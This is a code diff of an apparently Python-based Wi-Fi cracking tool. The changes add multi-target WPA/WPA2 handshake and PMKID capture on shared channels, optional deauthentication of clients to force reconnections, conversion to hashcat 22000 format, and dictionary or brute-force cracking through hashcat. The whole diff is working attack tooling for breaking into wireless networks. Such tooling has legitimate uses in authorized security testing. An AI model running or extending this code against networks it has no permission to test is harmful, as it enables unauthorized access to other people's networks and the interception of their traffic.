+                                result = {'bssid': bssid, 'status': 'not_found'}
+                                results.append(result)
+                                results_by_bssid[bssid] = result
+                            self.log.warning(f"Requested BSSID was not found in round {round_number}: {bssid}")
+                    if scan_success:
+                        for result in results:
+                            if result['status'] != 'captured' and result['bssid'] not in visible:
+                                result['status'] = 'not_found'
+                    save_results()
+                if not groups:
+                    self.log.info(f"Round {round_number} has no pending targets to capture")
+                for index, ((band, channel), networks) in enumerate(groups.items()):
+                    if time.monotonic() >= deadline or stop_guessing.is_set():
+                        break
+                    band_name = {1: '2.4GHz', 2: '5GHz', 3: '6GHz'}.get(band, 'unknown-band')
+                    channel_dir = join(self.batch_directory, 'channels', f'round-{round_number:04d}', f'{band_name}-{channel}')
+                    os.makedirs(channel_dir, mode=0o700)
+                    channel_capture = join(channel_dir, os.path.basename(original_capture))
+                    channel_hashes = join(channel_dir, os.path.basename(original_hashcat))
+                    self.capture_file = channel_capture
+                    self.hashcat_file = channel_hashes
+                    bssids = [network['bssid'].lower() for network in networks]
+                    group_results = [results_by_bssid[bssid] for bssid in bssids]
+                    with results_lock:
+                        for result in group_results:
+                            result.update(status='listening', channel_capture_file=channel_capture)
+                        save_results()
+                    self.log.info(f"[{index + 1}/{len(groups)} channels] Listening to {len(bssids)} APs on {band_name} channel {channel}")
+                    interrupted = False
+                    channel_processed = False
+                    hashes = {}
+                    try:
+                        try:
+                            if guess_enabled:
+                                hashes = self.capture_networks(
+                                    bssids, networks[0]['channel_object'], on_verified=publish_hashes, deadline=deadline)
+                            else:
+                                hashes = self.capture_networks(bssids, networks[0]['channel_object'], deadline=deadline)
+                        except KeyboardInterrupt:
+                            interrupted = True
+                            stop_guessing.set()
+                            try:
+                                hashes = self._convert_captures(bssids, quiet=True)
+                            except Exception as error:
+                                self.log.error(f"Could not validate the interrupted capture: {error}")
+
+                        publish_hashes(hashes)
+                        capture_paths = {result['bssid']: result['capture_file'] for result in group_results}
+                        if exists(channel_capture):
+                            self._split_channel_capture(channel_capture, capture_paths)
+                        report_file = os.path.splitext(channel_hashes)[0] + '.conversion.log'
+                        with results_lock:
+                            for result in group_results:
+                                if exists(report_file):
+                                    result['conversion_log'] = report_file
+                                if result['status'] != 'captured':
+                                    result['status'] = 'interrupted' if interrupted else 'failed'
+                            save_results()
+                        channel_processed = True
+                        if interrupted:
+                            raise KeyboardInterrupt
+
+                        for network in networks:
+                            result = results_by_bssid[network['bssid'].lower()]
+                            self.log.info(f"Capture result for {network['ssid']} ({result['bssid']}): {result['status']}")
+                    except KeyboardInterrupt:
+                        interrupted = True
+                        stop_guessing.set()
+                        with results_lock:
+                            for result in group_results:
+                                if result['status'] == 'listening':
+                                    result['status'] = 'interrupted'
+                        raise
+                    except Exception as error:
+                        with results_lock:
+                            for result in group_results:
+                                result['capture_error'] = str(error)
+                                if result['status'] == 'listening':
+                                    result.update(status='failed', error=str(error))
+                        self.log.error(f"Channel processing failed: {error}")
+                    finally:
+                        with results_lock:
+                            save_results()
+                        if (self.args.cleanup and not interrupted and channel_processed
+                                and all(self._cleanup_allowed(result, guess_enabled)
+                                        for result in group_results)):
+                            for path in (channel_capture, channel_hashes):
+                                if exists(path):
+                                    os.remove(path)
+
+                else:
+                    with results_lock:
+                        progress['rounds_completed'] += 1
+                with results_lock:
+                    save_results()
+                if self.args.rounds and rounds_this_start >= self.args.rounds:
+                    break
+                remaining = deadline - time.monotonic()
+                if remaining <= 0:
+                    break
+                delay = min(max(0, 10 - (time.monotonic() - round_started)), remaining)
+                if delay > 0:
+                    self.log.info(f"Next round scan in {delay:.1f}s")
+                    time.sleep(delay)
+            with results_lock:
+                progress['stop_reason'] = ('error' if guess_thread and guess_thread.error else
+                                          'interrupted' if stop_guessing.is_set() else
+                                          'duration_limit' if time.monotonic() >= deadline else 'round_limit')
+                save_results()
+            self.log.info(f"Batch scan/capture finished after {rounds_this_start} round(s) this start ({progress['stop_reason']})")
+            if guess_enabled:
+                self.log.info("Capture rounds finished. Waiting for pending offline guessing tasks.")
+        except BaseException as error:
+            stop_guessing.set()
+            with results_lock:
+                progress['stop_reason'] = 'interrupted' if isinstance(error, KeyboardInterrupt) else 'error'
+            raise
+        finally:
+            interrupted_while_waiting = False
+            if guess_thread is not None and guess_thread.ident is not None:
+                guess_thread.finish_capture()
+                while True:
+                    try:
+                        guess_thread.join(timeout=0.5)
+                        if not guess_thread.is_alive():
+                            break
+                    except KeyboardInterrupt:
+                        stop_guessing.set()
+                        interrupted_while_waiting = True
+                        with results_lock:
+                            progress['stop_reason'] = 'interrupted'
+            try:
+                if not stop_guessing.is_set():
+                    for result in results:
+                        if self._cleanup_allowed(result, guess_enabled):
+                            self.capture_file = result['capture_file']
+                            self.hashcat_file = result['hashcat_file']
+                            self.cleanup()
+            finally:
+                self.capture_file = original_capture
+                self.hashcat_file = original_hashcat
+                self.batch_directory = None
+                with results_lock:
+                    save_results()
+                self.log.info(f"Batch summary: {summary_path}")
+            if interrupted_while_waiting:
+                raise KeyboardInterrupt
+
+        failed = not results or bool(guess_thread and guess_thread.error) or any(
+            result['status'] != 'captured'
+            or bool(result.get('capture_error'))
+            or (guess_enabled and result.get('guess_status') not in ('recovered', 'exhausted'))
+            or result.get('fallback_status') == 'failed'
+            for result in results if not result.get('excluded')
+        )
+        return 1 if failed else 0
+
+    @staticmethod
+    def _split_channel_capture(capture_file: str, output_paths: Dict[str, str]) -> None:
+        """Preserve raw packets and timestamps in separate AP capture files."""
+        from scapy.layers.dot11 import Dot11, RadioTap
+        from scapy.utils import RawPcapReader, RawPcapWriter
+
+        with RawPcapReader(capture_file) as reader, ExitStack() as stack:
+            if reader.linktype not in (105, 127):
+                raise ValueError(f"Unsupported Wi-Fi capture link type: {reader.linktype}")
+            decoder = RadioTap if reader.linktype == 127 else Dot11
+            writers = {}
+            for bssid, path in output_paths.items():
+                writer = RawPcapWriter(path, linktype=reader.linktype,
+                                       snaplen=reader.snaplen, nano=reader.nano, sync=True)
+                stack.callback(writer.close)
+                writer.write_header(None)
+                writers[bssid] = writer
+            for raw, metadata in reader:
+                try:
+                    packet = decoder(raw)
+                    dot11 = packet.getlayer(Dot11)
+                except Exception:
+                    continue
+                if dot11 is None:
+                    continue
+                addresses = {address.lower() for address in (dot11.addr1, dot11.addr2, dot11.addr3)
+                             if address}
+                for bssid in addresses.intersection(writers):
+                    writers[bssid].write_packet(raw, sec=metadata.sec, usec=metadata.usec,
+                                               caplen=metadata.caplen, wirelen=metadata.wirelen)
+
+    @staticmethod
+    def _stop_capture_process(process) -> None:
+        """Stop the capture process group and reap the subprocess."""
+        try:
+            os.killpg(process.pid, signal.SIGTERM)
+        except ProcessLookupError:
+            process.terminate()
+        try:
+            process.wait(timeout=5)
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(process.pid, signal.SIGKILL)
+            except ProcessLookupError:
+                process.kill()
+            process.wait()
     
     def capture_network(self, bssid: str, channel) -> bool:
-        """Capture a WPA/WPA2 handshake for the selected network.
+        """Capture and validate a handshake for one selected AP."""
+        return bssid.lower() in self.capture_networks([bssid], channel)
+
+    @staticmethod
+    def _capture_filter(bssids: List[str]) -> str:
+        address_filters = [
+            f'(wlan addr1 {bssid} or wlan addr2 {bssid} or wlan addr3 {bssid})'
+            for bssid in bssids
+        ]
+        # Also match the aligned LLC header in padded three-address QoS frames.
+        padded_eapol = ('(type data and wlan[28:4] = 0xaaaa0300 and '
+                        '(wlan[32:4] = 0x0000888e or wlan[32:4] = 0x00f8888e))')
+        frames = ('(type mgt subtype beacon or type mgt subtype probe-resp '
+                  'or type mgt subtype assoc-req or type mgt subtype reassoc-req '
+                  'or ether proto 0x888e or ' + padded_eapol + ')')
+        return frames + ' and (' + ' or '.join(address_filters) + ')'
+
+    def capture_networks(self, bssids: List[str], channel,
+                         on_verified: Optional[Callable[[Dict[str, List[str]]], None]] = None,
+                         deadline: Optional[float] = None
+                         ) -> Dict[str, List[str]]:
+        """Capture WPA/WPA2 handshakes for APs sharing a channel.
 
         Lifecycle
         ---------
@@ -1664,48 +2454,64 @@ class WiFiCracker:
         --verbose, -vvv is passed to also surface DEBUG-level deauth events.
 
         Args:
-            bssid:   Target AP BSSID string (e.g. "AA:BB:CC:DD:EE:FF").
+            bssids:  Target AP BSSIDs sharing the selected channel.
             channel: CWChannel object returned by CWNetwork.wlanChannel().
                      Used for CoreWLAN channel tuning and, when channelNumber()
                      is extractable, passed as -c <n> to AirSnare.
+            on_verified: Called with newly usable AP hashes while listening.
+            deadline: Absolute monotonic time at which batch capture ends.
 
         Returns:
-            True if a handshake was captured and converted successfully.
+            Usable hash lines indexed by target BSSID.
         """
+        bssids = list(dict.fromkeys(bssid.lower() for bssid in bssids))
+        if not bssids:
+            return {}
+        if deadline is not None and time.monotonic() >= deadline:
+            self.log.info("Batch time limit reached before channel capture")
+            return {}
+        if self.args.dry_run:
+            self.log.info(f"DRY RUN: Would capture {', '.join(bssids)} for up to {self.args.capture_timeout}s")
+            return {bssid: [] for bssid in bssids}
+
+        process = None
+        verified_hashes = {}
         try:
+            if not self.sudo_session.ensure():
+                return {}
+            if not self.saved_ssid:
+                self.saved_ssid = self.cwlan_interface.ssid()
             # Step 1: Disassociate.  CoreWLAN requires the interface to be
             # disassociated before setWLANChannel_error_() can change the channel.
             self.cwlan_interface.disassociate()
 
             # Step 2: Set the channel
-            self.cwlan_interface.setWLANChannel_error_(channel, None)
+            success, error = self.cwlan_interface.setWLANChannel_error_(channel, None)
+            if not success or error:
+                self.log.error(f"Could not tune the target channel: {error}")
+                return {}
 
             # Determine the network interface
             iface = self.resolve_interface()
             if not iface:
                 self.log.error("No WiFi interface detected.")
-                return False
+                return {}
             self.log.info(f"Using interface: {iface}")
 
-            self.log.info(f"Initiating handshake capture on BSSID: {bssid}")
-
-            if self.args.dry_run:
-                self.log.info("DRY RUN: Would run airsnare capture (skipped)")
-                return True
+            self.log.info(f"Initiating shared handshake capture on {len(bssids)} BSSID(s): {', '.join(bssids)}")
 
             # Explain what's happening
             print("\n" + "="*70)
             print("Waiting for WPA Handshake")
             print("="*70)
-            print("\nAirSnare is now listening for a handshake. This happens when:")
+            print(f"\n{self.capture_tool} is now listening for a handshake. This happens when:")
             print("  1. A client connects to the network")
             print("  2. A client reconnects after disconnection")
 
             if not self.args.deauth:
-                print("\n⚠️  Deauth is DISABLED (-n flag)")
+                print("\nPassive capture is enabled")
                 print("  - Waiting passively for clients to connect naturally")
                 print("  - This can take 5-30 minutes or longer")
-                print("  - Recommendation: Enable deauth with -d flag for faster capture")
             else:
                 print("\n✓ Deauth is ENABLED")
                 print("  - Actively disconnecting clients to force reconnection")
@@ -1741,61 +2547,25 @@ class WiFiCracker:
             # Skip -c on macOS; the interface is already on the right channel.
             pass_channel = channel_number and platform.system() != 'Darwin'
 
-            if self.capture_tool == 'zizzania':
-                cmd = [
-                    'sudo', self.capture_path,
-                    '-i', iface,
-                    '-b', bssid,
-                    '-w', self.capture_file,
-                ]
-                if pass_channel:
-                    cmd.extend(['-c', str(channel_number)])
-                if not self.args.deauth:
-                    cmd.append('-n')  # passive mode -> no deauth
-                if self.args.verbose:
-                    cmd.append('-v')
+            if self.capture_tool == 'tcpdump':
+                cmd = ['sudo', '-n', self.capture_path, '-i', iface, '-I', '-U', '-n',
+                       '-s', '0', '-w', self.capture_file, self._capture_filter(bssids)]
             else:
-                cmd = [
-                    'sudo', self.capture_path,
-                    '-i', iface,
-                    '-b', bssid,
-                    '-w', self.capture_file,
-                ]
+                cmd = ['sudo', '-n', self.capture_path, '-i', iface, '-w', self.capture_file]
+                for bssid in bssids:
+                    cmd.extend(['-b', bssid])
                 if pass_channel:
                     cmd.extend(['-c', str(channel_number)])
                 if not self.args.deauth:
-                    # Passive mode: pass ONLY -n. AirSnare treats -n together with
-                    # any CLI deauth option (-d/-a/-t) as contradictory and exits.
-                    # Its conflict check keys on whether those flags appear on the
-                    # command line, not on the resulting state, so config-file
-                    # deauth values are ignored under -n and never trigger it.
-                    # (Older AirSnare keyed on state, so we used to pass the
-                    # defaults explicitly to override ~/.airsnarerc. That
-                    # workaround now causes the very conflict it once avoided —
-                    # see issue #12.)
                     cmd.append('-n')
-                # AirSnare default log level is ERROR (0); -v raises it to INFO (1)
-                # which is required to see "New client" and "^_^ Full handshake" events.
-                # With AirJack verbose, add -vvv to also see deauth debug messages.
-                if self.args.verbose:
-                    cmd.append('-vvv')
+                if self.capture_tool == 'zizzania':
+                    if self.args.verbose:
+                        cmd.append('-v')
                 else:
-                    cmd.append('-v')
+                    cmd.append('-vvv' if self.args.verbose else '-v')
 
             if self.args.verbose:
                 self.log.debug(f"Running command: {' '.join(cmd)}")
-
-            # Cache sudo credentials before we lose the controlling terminal.
-            # start_new_session=True (used below) calls setsid(), which detaches
-            # the child from the controlling tty so sudo cannot prompt for a
-            # password.  Running "sudo -v" here — while we still own the tty —
-            # refreshes the credential cache so the subsequent sudo invocation
-            # succeeds without prompting.
-            self.log.info("Requesting sudo credentials for capture tool...")
-            ret = subprocess.run(['sudo', '-v'])
-            if ret.returncode != 0:
-                self.log.error("sudo authentication failed; cannot start capture.")
-                return
 
             # Launch AirSnare and stream its output.
             #
@@ -1806,15 +2576,19 @@ class WiFiCracker:
             # tool to appear frozen. A daemon reader thread drains stdout into a
             # queue; the main loop uses queue.get(timeout=0.5) which unblocks every
             # 0.5 s so the elapsed-time check always fires on schedule.
+            reader = None
             try:
+                # Keep the same terminal session for sudo's credential cache.
+                # Set the process group in a fresh interpreter, avoiding
+                # preexec_fn in a parent with the sudo renewal thread running.
+                launcher = 'import os\nimport sys\nos.setpgrp()\nos.execvp(sys.argv[1], sys.argv[1:])\n'
                 process = subprocess.Popen(
-                    cmd,
+                    [sys.executable, '-c', launcher] + cmd,
                     stdout=subprocess.PIPE,
                     stderr=subprocess.STDOUT,  # merge stderr into stdout pipe
                     text=True,
                     bufsize=1,                 # line-buffered (requires text=True)
                     universal_newlines=True,
-                    preexec_fn=os.setpgrp,     # new process group (not session) → killpg works, /dev/tty preserved for sudo
                 )
 
                 # Background reader thread: drain stdout → queue until EOF.
@@ -1836,29 +2610,82 @@ class WiFiCracker:
                 reader.start()
 
                 # Session state for diagnostics and early-exit decisions.
-                timeout_seconds = 600   # 10-minute cap; configurable in future
-                start_time = time.time()
+                start_time = time.monotonic()
+                timeout_seconds = self.args.capture_timeout
+                if deadline is not None:
+                    timeout_seconds = max(0, min(timeout_seconds, deadline - start_time))
+                capture_deadline = float(timeout_seconds)
+                handshake_grace = getattr(self.args, 'handshake_grace', None)
+                stopped_early = False
                 clients_seen: set = set()
                 deauth_sent = 0
                 handshake_found = False
+                next_validation_time = 0.0
+                next_progress_time = 0.0
+                last_checked_size = -1
 
-                print(f"[INFO] Capture timeout: {timeout_seconds // 60} minutes\n")
+                print(f"[INFO] Capture timeout: {timeout_seconds:g} seconds\n")
 
                 # Main output/timeout loop.
                 # queue.get(timeout=0.5) blocks for at most 0.5 s, so the elapsed
                 # check fires every half-second even when AirSnare is quiet.
                 while True:
-                    elapsed = time.time() - start_time
-                    if elapsed > timeout_seconds:
-                        print(f"\n[TIMEOUT] Capture exceeded {timeout_seconds // 60} minutes")
+                    if self.batch_stop_event is not None and self.batch_stop_event.is_set():
+                        raise KeyboardInterrupt
+                    elapsed = time.monotonic() - start_time
+                    can_validate = self.capture_tool == 'tcpdump' or handshake_found
+                    validation_due = elapsed >= next_validation_time or elapsed >= capture_deadline
+                    if can_validate and elapsed < timeout_seconds and validation_due:
+                        next_validation_time = elapsed + 2
+                        capture_size = os.path.getsize(self.capture_file) if exists(self.capture_file) else 0
+                        if capture_size > 0 and capture_size != last_checked_size:
+                            last_checked_size = capture_size
+                            current_hashes = self._convert_captures(
+                                bssids, quiet=True, timeout=min(30, timeout_seconds - elapsed))
+                            previous_count = len(verified_hashes)
+                            newly_completed = [bssid for bssid in current_hashes if bssid not in verified_hashes]
+                            verified_hashes.update(current_hashes)
+                            handshake_found = handshake_found or bool(verified_hashes)
+                            if len(verified_hashes) > previous_count:
+                                for bssid in newly_completed:
+                                    self.log.info(f"Usable handshake or PMKID verified for {bssid}")
+                                if on_verified is not None:
+                                    on_verified({bssid: verified_hashes[bssid] for bssid in newly_completed})
+                                print(f"\nUsable hashes verified for {len(verified_hashes)}/{len(bssids)} APs")
+                                if handshake_grace is not None:
+                                    capture_deadline = min(timeout_seconds,
+                                                           time.monotonic() - start_time + handshake_grace)
+                            if len(verified_hashes) == len(bssids):
+                                print("\n✓ ALL TARGET HANDSHAKES VERIFIED! Finishing capture...")
+                                stopped_early = True
+                                break
+                    elapsed = time.monotonic() - start_time
+                    if elapsed >= next_progress_time:
+                        next_progress_time = elapsed + 10
+                        capture_size = os.path.getsize(self.capture_file) if exists(self.capture_file) else 0
+                        remaining = max(0, capture_deadline - elapsed)
+                        self.log.info(
+                            f"Capture progress on channel {channel_number}, elapsed {elapsed:.0f}s, "
+                            f"remaining {remaining:.0f}s, data {capture_size / 1024:.1f} KiB, "
+                            f"verified {len(verified_hashes)}/{len(bssids)}, "
+                            f"waiting {len(bssids) - len(verified_hashes)} APs")
+                    if elapsed >= capture_deadline:
+                        if capture_deadline < timeout_seconds:
+                            print(f"\n[CHANNEL] No newly completed AP during the {handshake_grace}s grace period")
+                        else:
+                            print(f"\n[TIMEOUT] Capture reached {timeout_seconds:g} seconds")
                         print("\n" + "="*70)
                         print("Diagnostics:")
                         print("="*70)
-                        print(f"  • Clients discovered: {len(clients_seen)}")
-                        print(f"  • Deauth frames sent: {deauth_sent}")
-                        print(f"  • Handshake captured: {handshake_found}")
+                        if self.capture_tool != 'tcpdump':
+                            print(f"  • Clients discovered: {len(clients_seen)}")
+                            print(f"  • Deauth frames sent: {deauth_sent}")
+                            print(f"  • Handshake detected: {handshake_found}")
+                        print(f"  • APs with verified hashes: {len(verified_hashes)}/{len(bssids)}")
 
-                        if deauth_sent == 0 and self.args.deauth:
+                        if self.capture_tool == 'tcpdump':
+                            print("\nThe capture window ended with some target hashes still missing.")
+                        elif deauth_sent == 0 and self.args.deauth:
                             print("\n⚠️  WARNING: No deauth frames were sent!")
                             print("  Possible causes:")
                             print("  1. AirSnare lacks permissions for packet injection")
@@ -1868,7 +2695,7 @@ class WiFiCracker:
                             print("\n⚠️  WARNING: No clients discovered!")
                             print("  The network may have no active clients")
                         else:
-                            print("\n⚠️  Clients seen but no handshake captured")
+                            print("\n⚠️  Some targets have no usable hash in this capture")
                             print("  Possible causes:")
                             print("  1. Clients are not reconnecting")
                             print("  2. Handshake packets are being missed")
@@ -1880,19 +2707,8 @@ class WiFiCracker:
                         print("  • Check if network is WPA2 (not WPA3-only)")
                         print("="*70)
 
-                        try:
-                            os.killpg(os.getpgid(process.pid), signal.SIGTERM)
-                        except ProcessLookupError:
-                            pass
-                        try:
-                            process.wait(timeout=5)
-                        except subprocess.TimeoutExpired:
-                            try:
-                                os.killpg(os.getpgid(process.pid), signal.SIGKILL)
-                            except ProcessLookupError:
-                                pass
-                            process.wait()
-                        return False
+                        stopped_early = True
+                        break
 
                     # Try to fetch the next line; yield control after 0.5 s if
                     # no output arrived (allows the timeout check above to fire).
@@ -1941,7 +2757,7 @@ class WiFiCracker:
                     # dissector.c: zz_info("^_^ Full handshake ...") / zz_info("^_^ PMKID ...")
                     elif '^_^ Full handshake' in line or '^_^ PMKID' in line:
                         handshake_found = True
-                        print("\n✓ HANDSHAKE CAPTURED! Finishing capture...")
+                        print("\nHandshake detected. Validating the capture while listening...")
 
                     # "[!] Packet injection failed (...) — built-in Wi-Fi adapters on macOS
                     #      do not support monitor-mode injection; use passive mode (-n) or
@@ -1953,83 +2769,205 @@ class WiFiCracker:
                         print("   See: https://github.com/rtulke/airsnare#packet-injection-deauth")
 
                 # AirSnare exited normally (EOF on stdout).
-                return_code = process.wait()
-                if return_code != 0:
+                if stopped_early and process.poll() is None:
+                    self._stop_capture_process(process)
+                return_code = process.wait(timeout=5)
+                if return_code != 0 and not stopped_early:
                     self.log.error(f"AirSnare exited with code {return_code}")
-                    return False
 
             except KeyboardInterrupt:
                 self.log.warning("\nCapture interrupted by user")
                 # process.terminate() only signals the sudo wrapper, leaving
                 # the airsnare child orphaned in RFMON mode. Kill the entire
                 # process group (sudo + airsnare) so nothing is left behind.
-                try:
-                    os.killpg(os.getpgid(process.pid), signal.SIGTERM)
-                except ProcessLookupError:
-                    pass
-                try:
-                    process.wait(timeout=5)
-                except subprocess.TimeoutExpired:
-                    try:
-                        os.killpg(os.getpgid(process.pid), signal.SIGKILL)
-                    except ProcessLookupError:
-                        pass
-                    process.wait()
-                return False
+                if process is not None:
+                    self._stop_capture_process(process)
+                if self.batch_mode:
+                    raise
+                return {}
+            finally:
+                if process is not None and process.poll() is None:
+                    self._stop_capture_process(process)
+                if reader is not None:
+                    reader.join(timeout=1)
+                if process is not None and process.stdout is not None:
+                    process.stdout.close()
 
-            # Check if capture file was created
-            if not exists(self.capture_file):
-                self.log.error(f"Capture file was not created: {self.capture_file}")
-                self.log.error("This may indicate that no handshake was captured.")
-                return False
+            final_hashes = self._convert_captures(bssids)
+            newly_completed = {bssid: rows for bssid, rows in final_hashes.items()
+                               if bssid not in verified_hashes}
+            verified_hashes.update(final_hashes)
+            if on_verified is not None and newly_completed:
+                on_verified(newly_completed)
+            return verified_hashes
 
-            # Convert the capture to hashcat-22000 format.
-            # hcxpcapngtool path was resolved in setup_tools() at startup to avoid
-            # discovering a missing binary after a 10-minute capture session.
-            self.log.info("Converting capture to hashcat format...")
-            conv_cmd = [self.hcxpcapngtool_path, '-o', self.hashcat_file, self.capture_file]
-
-            if self.args.verbose:
-                self.log.debug(f"Running command: {' '.join(conv_cmd)}")
-
-            process = subprocess.run(
-                conv_cmd,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.PIPE,
-                text=True
-            )
-
-            if process.returncode != 0:
-                self.log.error(f"Conversion error: {process.stderr}")
-                return False
-
-            # Verify the hashcat file was created
-            if not exists(self.hashcat_file):
-                self.log.error(f"Hashcat file was not created: {self.hashcat_file}")
-                self.log.error("Possible reasons:")
-                self.log.error("1. No valid handshake was captured in the pcap file")
-                self.log.error("2. The capture file format is incorrect")
-                self.log.error("3. hcxpcapngtool encountered an error")
-                if self.args.verbose:
-                    self.log.error(f"hcxpcapngtool output: {process.stdout}")
-                return False
-
-            self.log.info("Handshake ready for cracking.")
-            return True
-            
         except Exception as e:
             self.log.error(f"Error during capture: {e}")
-            return False
+            return verified_hashes
+
+    def _convert_capture(self, bssid: str, quiet: bool = False) -> bool:
+        """Validate a fresh conversion for one target AP."""
+        return bssid.lower() in self._convert_captures([bssid], quiet=quiet)
+
+    @staticmethod
+    def _strip_radiotap_padding(raw: bytes) -> bytes:
+        """Remove capture-only MAC alignment bytes while preserving frame data."""
+        if len(raw) < 8:
+            return raw
+        header_length = int.from_bytes(raw[2:4], 'little')
+        first_present = int.from_bytes(raw[4:8], 'little')
+        if header_length < 8 or header_length + 2 > len(raw) or not first_present & 2:
+            return raw
+        fields_offset = 8
+        present = first_present
+        while present & 0x80000000:
+            if fields_offset + 4 > header_length:
+                return raw
+            present = int.from_bytes(raw[fields_offset:fields_offset + 4], 'little')
+            fields_offset += 4
+        flags_offset = fields_offset
+        if first_present & 1:
+            flags_offset = ((fields_offset + 7) & ~7) + 8
+        if flags_offset >= header_length or not raw[flags_offset] & 0x20:
+            return raw
+        frame_control = int.from_bytes(raw[header_length:header_length + 2], 'little')
+        if frame_control & 0x000c != 0x0008:
+            return raw
+        mac_header_length = 24
+        if frame_control & 0x0300 == 0x0300:
+            mac_header_length += 6
+        if frame_control & 0x0080:
+            mac_header_length += 2
+            if frame_control & 0x8000:
+                mac_header_length += 4
+        padding_length = -mac_header_length % 4
+        payload_offset = header_length + mac_header_length
+        if payload_offset + padding_length > len(raw):
+            return raw
+        prefix = bytearray(raw[:payload_offset])
+        prefix[flags_offset] &= ~0x20
+        return bytes(prefix) + raw[payload_offset + padding_length:]
+
+    @classmethod
+    def _normalize_capture_padding(cls, capture_file: str, output_dir: str) -> Optional[str]:
+        """Build a converter snapshot when a classic radiotap PCAP has padding."""
+        from scapy.utils import RawPcapReader, RawPcapWriter
+
+        with open(capture_file, 'rb') as source:
+            magic = source.read(4)
+        if magic not in (b'\xd4\xc3\xb2\xa1', b'\xa1\xb2\xc3\xd4',
+                         b'\x4d\x3c\xb2\xa1', b'\xa1\xb2\x3c\x4d'):
+            return None
+        temporary_capture = None
+        changed = False
+        try:
+            with RawPcapReader(capture_file) as reader:
+                if reader.linktype != 127:
+                    return None
+                descriptor, temporary_capture = tempfile.mkstemp(
+                    prefix='.airjack-padding-', suffix='.pcap', dir=output_dir)
+                os.close(descriptor)
+                writer = RawPcapWriter(temporary_capture, linktype=reader.linktype,
+                                       snaplen=reader.snaplen, nano=reader.nano)
+                try:
+                    writer.write_header(None)
+                    for raw, metadata in reader:
+                        normalized = cls._strip_radiotap_padding(raw)
+                        changed = changed or normalized != raw
+                        removed = len(raw) - len(normalized)
+                        writer.write_packet(normalized, sec=metadata.sec, usec=metadata.usec,
+                                            caplen=len(normalized), wirelen=metadata.wirelen - removed)
+                finally:
+                    writer.close()
+            if changed:
+                return temporary_capture
+            return None
+        except BaseException:
+            changed = False
+            raise
+        finally:
+            if temporary_capture is not None and not changed:
+                os.remove(temporary_capture)
+
+    def _convert_captures(self, bssids: List[str], quiet: bool = False,
+                          timeout: float = 30) -> Dict[str, List[str]]:
+        """Validate a fresh conversion and publish hashes for target APs."""
+        if not exists(self.capture_file) or os.path.getsize(self.capture_file) == 0:
+            if not quiet:
+                self.log.error(f"Capture file is missing or empty: {self.capture_file}")
+            return {}
+
+        output_dir = dirname(abspath(self.hashcat_file))
+        descriptor, temporary_file = tempfile.mkstemp(
+            prefix='.airjack-', suffix='.hc22000', dir=output_dir)
+        os.close(descriptor)
+        report_file = os.path.splitext(self.hashcat_file)[0] + '.conversion.log'
+        temporary_capture = None
+
+        try:
+            if not quiet:
+                self.log.info("Converting capture to hashcat format...")
+            temporary_capture = self._normalize_capture_padding(self.capture_file, output_dir)
+            conversion_input = temporary_capture or self.capture_file
+            command = [self.hcxpcapngtool_path, '-o', temporary_file, conversion_input]
+            self.log.debug(f"Running command: {' '.join(command)}")
+            try:
+                result = subprocess.run(command, capture_output=True, text=True, timeout=timeout)
+            except subprocess.TimeoutExpired:
+                if not quiet:
+                    self.log.error("Capture conversion timed out.")
+                return {}
+            with open(report_file, 'w', encoding='utf-8') as report:
+                report.write(result.stdout or '')
+                report.write(result.stderr or '')
+
+            if result.returncode != 0:
+                if not quiet:
+                    self.log.error(f"Conversion failed. Diagnostic report: {report_file}")
+                return {}
+
+            targets = {bssid.lower().replace(':', ''): bssid.lower() for bssid in bssids}
+            target_hashes = {}
+            if exists(temporary_file):
+                with open(temporary_file, encoding='utf-8', errors='replace') as hashes:
+                    for line in hashes:
+                        fields = line.rstrip().split('*')
+                        if len(fields) > 3 and fields[0] == 'WPA' and fields[3].lower() in targets:
+                            bssid = targets[fields[3].lower()]
+                            target_hashes.setdefault(bssid, []).append(line.rstrip() + '\n')
+            if not target_hashes:
+                if not quiet:
+                    self.log.error(f"No usable target hashes. Diagnostic report: {report_file}")
+                return {}
+
+            if self.batch_mode:
+                with open(temporary_file, 'w', encoding='utf-8') as hashes:
+                    for rows in target_hashes.values():
+                        hashes.writelines(rows)
+            os.replace(temporary_file, self.hashcat_file)
+            if not quiet:
+                self.log.info("Handshake ready for cracking.")
+            return target_hashes
+        finally:
+            if exists(temporary_file):
+                os.remove(temporary_file)
+            if temporary_capture is not None and exists(temporary_capture):
+                os.remove(temporary_capture)
     
-    def crack_capture(self) -> bool:
+    def crack_capture(self, hashcat_file: Optional[str] = None,
+                      stop_event: Optional[threading.Event] = None,
+                      task: Optional[Any] = None) -> bool:
         """Crack the captured handshake.
-        
+
+        An explicit hash path keeps a background task independent of the
+        capture files selected by the main thread.
+
         Returns:
             bool: True if successful, False otherwise
         """
-        # Check if capture file exists
-        if not exists(self.hashcat_file):
-            self.log.error(f"Capture file not found: {self.hashcat_file}")
+        hashcat_file = self.hashcat_file if hashcat_file is None else hashcat_file
+        if not exists(hashcat_file):
+            self.log.error(f"Capture file not found: {hashcat_file}")
             return False
             
         # Ask user to select a cracking method from menu
@@ -2071,12 +3009,12 @@ class WiFiCracker:
                 return True
                 
             # Build command
-            cmd = [self.hashcat_path, '-m', '22000', self.hashcat_file, wordlist]
+            cmd = [self.hashcat_path, '-m', '22000', hashcat_file, wordlist]
             if self.args.optimize:
                 cmd.append('-O')
                 
             # Run hashcat for dictionary attack
-            return self._run_hashcat(cmd)
+            return self._run_hashcat(cmd, hashcat_file=hashcat_file, stop_event=stop_event, task=task)
             
         elif method == 2:  # Brute-force attack
             # Get the brute-force pattern
@@ -2092,22 +3030,26 @@ class WiFiCracker:
                 return True
                 
             # Build command
-            cmd = [self.hashcat_path, '-m', '22000', '-a', '3', self.hashcat_file, pattern]
+            cmd = [self.hashcat_path, '-m', '22000', '-a', '3', hashcat_file, pattern]
             if self.args.optimize:
                 cmd.append('-O')
                 
             # Run hashcat for brute-force attack
-            return self._run_hashcat(cmd)
+            return self._run_hashcat(cmd, hashcat_file=hashcat_file, stop_event=stop_event, task=task)
             
         elif method == 3:  # Manual mode
-            self.log.info(f"Manual mode selected. Run hashcat against: {self.hashcat_file}")
-            print(f"\nRun hashcat against: {self.hashcat_file}")
-            print(f"Example command: {self.hashcat_path} -m 22000 {self.hashcat_file} <wordlist>")
+            self.log.info(f"Manual mode selected. Run hashcat against: {hashcat_file}")
+            print(f"\nRun hashcat against: {hashcat_file}")
+            print(f"Example command: {self.hashcat_path} -m 22000 {hashcat_file} <wordlist>")
             return True
             
         return False
     
